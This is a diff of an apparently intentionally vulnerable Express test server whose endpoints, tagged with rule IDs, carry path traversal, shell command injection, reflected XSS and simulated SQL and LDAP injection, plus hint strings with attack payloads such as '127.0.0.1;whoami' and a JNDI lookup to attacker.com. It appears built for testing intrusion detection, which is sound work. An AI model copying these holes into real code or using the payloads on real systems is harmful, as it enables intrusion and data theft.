@@ -33,7 +33,7 @@ const upload = multer({ storage });
 app.get('/api/file', (req, res) => {
     const filename = req.query.name; // VULNERABLE: no path sanitization
     if (!filename) return res.json({ error: 'Missing filename parameter', hint: 'Try: /api/file?name=../../../etc/passwd' });
-    
+
     const filepath = path.join(__dirname, 'public', filename);
     try {
         if (fs.existsSync(filepath)) {
@@ -63,7 +63,7 @@ app.post('/login', (req, res) => {
 app.get('/api/search', (req, res) => {
     const query = req.query.q; // VULNERABLE: directly used in "SQL query"
     if (!query) return res.json({ hint: "Try: /api/search?q=' UNION SELECT * FROM users--" });
-    
+
     // Simulate SQL query (not actually connecting to a DB)
     const fakeSQL = `SELECT * FROM products WHERE name LIKE '%${query}%'`;
     res.json({
@@ -94,7 +94,7 @@ app.post('/api/search', (req, res) => {
 app.get('/api/reflect', (req, res) => {
     const input = req.query.input; // VULNERABLE: reflected XSS
     if (!input) return res.json({ hint: 'Try: /api/reflect?input=<script>alert(1)</script>' });
-    
+
     // Return HTML with unsanitized input (VULNERABLE)
     res.send(`
         <html>
@@ -121,7 +121,7 @@ app.post('/api/comment', (req, res) => {
 app.get('/api/ping', (req, res) => {
     const host = req.query.host; // VULNERABLE: command injection
     if (!host) return res.json({ hint: 'Try: /api/ping?host=127.0.0.1;whoami' });
-    
+
     // VULNERABLE: unsanitized input passed to shell
     const cmd = process.platform === 'win32' ? `ping -n 2 ${host}` : `ping -c 2 ${host}`;
     exec(cmd, { timeout: 10000 }, (error, stdout, stderr) => {
@@ -137,7 +137,7 @@ app.get('/api/ping', (req, res) => {
 app.get('/api/dns', (req, res) => {
     const domain = req.query.domain; // VULNERABLE: command injection
     if (!domain) return res.json({ hint: 'Try: /api/dns?domain=google.com|whoami' });
-    
+
     const cmd = process.platform === 'win32' ? `nslookup ${domain}` : `dig ${domain}`;
     exec(cmd, { timeout: 10000 }, (error, stdout, stderr) => {
         res.json({
@@ -168,7 +168,7 @@ app.get('/cgi-bin/vulnerable', (req, res) => {
 app.get('/api/log', (req, res) => {
     const username = req.query.username; // VULNERABLE: logged without sanitization
     if (!username) return res.json({ hint: 'Try: /api/log?username=${jndi:ldap://attacker.com/exploit}' });
-    
+
     // Simulate logging the input (VULNERABLE to Log4Shell-style JNDI injection)
     console.log(`[LOG] User login attempt: ${username}`);
     res.json({
@@ -195,24 +195,24 @@ app.post('/api/xml', (req, res) => {
 });
 
 // --- SID 1000026: LDAP Injection ---
-app.get('/api/ldap', (req, res) => {
-    const username = req.query.user; // VULNERABLE: LDAP injection
-    if (!username) return res.json({ hint: 'Try: /api/ldap?user=*)(uid=*))(|(uid=*' });
-    
-    const ldapFilter = `(&(uid=${username})(objectClass=person))`;
-    res.json({
-        success: true,
-        message: 'LDAP search executed',
-        filter_used: ldapFilter,
-        results: [{ dn: `uid=${username},ou=users,dc=example,dc=com`, cn: 'Test User' }],
-        warning: 'VULNERABLE: Input directly interpolated into LDAP filter'
-    });
-});
+// app.get('/api/ldap', (req, res) => {
+//     const username = req.query.user; // VULNERABLE: LDAP injection
+//     if (!username) return res.json({ hint: 'Try: /api/ldap?user=*)(uid=*))(|(uid=*' });
+
+//     const ldapFilter = `(&(uid=${username})(objectClass=person))`;
+//     res.json({
+//         success: true,
+//         message: 'LDAP search executed',
+//         filter_used: ldapFilter,
+//         results: [{ dn: `uid=${username},ou=users,dc=example,dc=com`, cn: 'Test User' }],
+//         warning: 'VULNERABLE: Input directly interpolated into LDAP filter'
+//     });
+// });
 
 // --- SID 1000027: Malicious File Upload ---
 app.post('/api/upload', upload.single('file'), (req, res) => {
     if (!req.file) return res.json({ error: 'No file uploaded' });
-    
+
     res.json({
         success: true,
         message: 'File uploaded successfully',
@@ -272,7 +272,7 @@ app.get('/api/check-agent', (req, res) => {
     const ua = req.headers['user-agent'] || 'EMPTY';
     const suspicious = ['Python-urllib', 'Go-http-client', 'Wget', 'libwww-perl'];
     const isSuspicious = suspicious.some(s => ua.includes(s)) || ua === 'EMPTY';
-    
+
     res.json({
         success: true,
         user_agent: ua,
